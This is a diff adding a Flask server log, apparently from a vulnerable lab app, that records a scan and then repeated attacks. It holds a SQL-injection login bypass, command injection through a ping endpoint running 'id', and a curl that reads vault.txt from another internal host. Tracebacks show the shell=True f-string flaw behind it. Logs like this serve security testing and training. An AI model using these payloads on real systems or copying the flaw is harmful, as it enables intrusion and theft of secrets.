@@ -1,0 +1,105 @@
+2026-12-02 13:02:31,144 INFO [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on all addresses (0.0.0.0)
+ * Running on http://127.0.0.1:8080
+ * Running on http://172.29.0.10:8080
+2026-12-02 13:02:31,144 INFO [33mPress CTRL+C to quit[0m
+2026-12-02 13:03:24,307 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.0" 200 -
+2026-12-02 13:03:24,342 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /robots.txt HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,342 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.1" 200 -
+2026-12-02 13:03:24,343 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /.git/HEAD HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,344 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,344 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.0" 200 -
+2026-12-02 13:03:24,345 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[32mGET http://www.google.com HTTP/1.0[0m" 308 -
+2026-12-02 13:03:24,346 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mPROPFIND / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,346 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mPOST / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,346 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mPOST /sdk HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,347 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mPROPFIND / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,348 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,348 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,349 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /nmaplowercheck1796216604 HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,354 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /favicon.ico HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,355 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,355 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mZZDE / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,356 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[32mHEAD http://www.google.com HTTP/1.0[0m" 308 -
+2026-12-02 13:03:24,356 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /evox/about HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,357 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mGET /HNAP1 HTTP/1.1[0m" 404 -
+2026-12-02 13:03:24,357 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mPROPFIND / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,362 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[33mCONNECT www.google.com:80 HTTP/1.0[0m" 404 -
+2026-12-02 13:03:24,362 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,362 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "[31m[1mPOST / HTTP/1.1[0m" 405 -
+2026-12-02 13:03:24,363 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.1" 200 -
+2026-12-02 13:03:24,366 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,368 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,370 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,372 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,375 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,377 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "OPTIONS / HTTP/1.1" 200 -
+2026-12-02 13:03:24,380 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.0" 200 -
+2026-12-02 13:03:24,382 INFO 172.29.0.1 - - [02/Dec/2026 13:03:24] "GET / HTTP/1.1" 200 -
+2026-12-02 13:07:38,001 INFO LOGIN_ATTEMPT user=admin' OR '1'='1' -- ip=172.29.0.1
+2026-12-02 13:07:38,002 WARNING LOGIN_SUCCESS user=admin role=administrator
+2026-12-02 13:07:38,002 INFO 172.29.0.1 - - [02/Dec/2026 13:07:38] "POST /login HTTP/1.1" 200 -
+2026-12-02 13:07:38,010 WARNING DIAG_CMD host=127.0.0.1; id && hostname -I ip=172.29.0.1
+2026-12-02 13:07:38,019 INFO 172.29.0.1 - - [02/Dec/2026 13:07:38] "GET /diag/ping?host=127.0.0.1;+id+%26%26+hostname+-I HTTP/1.1" 200 -
+2026-12-02 13:07:38,028 WARNING DIAG_CMD host=127.0.0.1; curl -s http://172.30.0 ip=172.29.0.1
+2026-12-02 13:07:41,113 ERROR Exception on /diag/ping [GET]
+Traceback (most recent call last):
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 1511, in wsgi_app
+    response = self.full_dispatch_request()
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 919, in full_dispatch_request
+    rv = self.handle_user_exception(e)
+         ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 917, in full_dispatch_request
+    rv = self.dispatch_request()
+         ^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 902, in dispatch_request
+    return self.ensure_sync(self.view_functions[rule.endpoint])(**view_args)  # type: ignore[no-any-return]
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/app/vuln_web.py", line 45, in ping
+    out = subprocess.check_output(f"ping -c 1 {host}", shell=True, stderr=subprocess.STDOUT, text=True)
+          ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/subprocess.py", line 466, in check_output
+    return run(*popenargs, stdout=PIPE, timeout=timeout, check=True,
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/subprocess.py", line 571, in run
+    raise CalledProcessError(retcode, process.args,
+subprocess.CalledProcessError: Command 'ping -c 1 127.0.0.1; curl -s http://172.30.0' returned non-zero exit status 7.
+2026-12-02 13:07:41,115 INFO 172.29.0.1 - - [02/Dec/2026 13:07:41] "[35m[1mGET /diag/ping?host=127.0.0.1;+curl+-s+http://172.30.0 HTTP/1.1[0m" 500 -
+2026-12-02 13:08:44,488 INFO LOGIN_ATTEMPT user=admin' OR '1'='1' -- ip=172.29.0.1
+2026-12-02 13:08:44,488 WARNING LOGIN_SUCCESS user=admin role=administrator
+2026-12-02 13:08:44,488 INFO 172.29.0.1 - - [02/Dec/2026 13:08:44] "POST /login HTTP/1.1" 200 -
+2026-12-02 13:08:44,496 WARNING DIAG_CMD host=127.0.0.1; id && hostname -I ip=172.29.0.1
+2026-12-02 13:08:44,502 INFO 172.29.0.1 - - [02/Dec/2026 13:08:44] "GET /diag/ping?host=127.0.0.1;+id+%26%26+hostname+-I HTTP/1.1" 200 -
+2026-12-02 13:08:44,511 WARNING DIAG_CMD host=127.0.0.1; curl -s http://172.30.0 ip=172.29.0.1
+2026-12-02 13:08:47,577 ERROR Exception on /diag/ping [GET]
+Traceback (most recent call last):
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 1511, in wsgi_app
+    response = self.full_dispatch_request()
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 919, in full_dispatch_request
+    rv = self.handle_user_exception(e)
+         ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 917, in full_dispatch_request
+    rv = self.dispatch_request()
+         ^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/site-packages/flask/app.py", line 902, in dispatch_request
+    return self.ensure_sync(self.view_functions[rule.endpoint])(**view_args)  # type: ignore[no-any-return]
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/app/vuln_web.py", line 45, in ping
+    out = subprocess.check_output(f"ping -c 1 {host}", shell=True, stderr=subprocess.STDOUT, text=True)
+          ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/subprocess.py", line 466, in check_output
+    return run(*popenargs, stdout=PIPE, timeout=timeout, check=True,
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/local/lib/python3.11/subprocess.py", line 571, in run
+    raise CalledProcessError(retcode, process.args,
+subprocess.CalledProcessError: Command 'ping -c 1 127.0.0.1; curl -s http://172.30.0' returned non-zero exit status 7.
+2026-12-02 13:08:47,578 INFO 172.29.0.1 - - [02/Dec/2026 13:08:47] "[35m[1mGET /diag/ping?host=127.0.0.1;+curl+-s+http://172.30.0 HTTP/1.1[0m" 500 -
+2026-12-02 13:09:46,475 INFO LOGIN_ATTEMPT user=admin' OR '1'='1' -- ip=172.29.0.1
+2026-12-02 13:09:46,476 WARNING LOGIN_SUCCESS user=admin role=administrator
+2026-12-02 13:09:46,476 INFO 172.29.0.1 - - [02/Dec/2026 13:09:46] "POST /login HTTP/1.1" 200 -
+2026-12-02 13:09:46,483 WARNING DIAG_CMD host=127.0.0.1; id && hostname -I ip=172.29.0.1
+2026-12-02 13:09:46,490 INFO 172.29.0.1 - - [02/Dec/2026 13:09:46] "GET /diag/ping?host=127.0.0.1;+id+%26%26+hostname+-I HTTP/1.1" 200 -
+2026-12-02 13:09:46,498 WARNING DIAG_CMD host=127.0.0.1; curl -s http://172.30.0.20:8000/vault.txt ip=172.29.0.1
+2026-12-02 13:09:46,510 INFO 172.29.0.1 - - [02/Dec/2026 13:09:46] "GET /diag/ping?host=127.0.0.1;+curl+-s+http://172.30.0.20:8000/vault.txt HTTP/1.1" 200 -
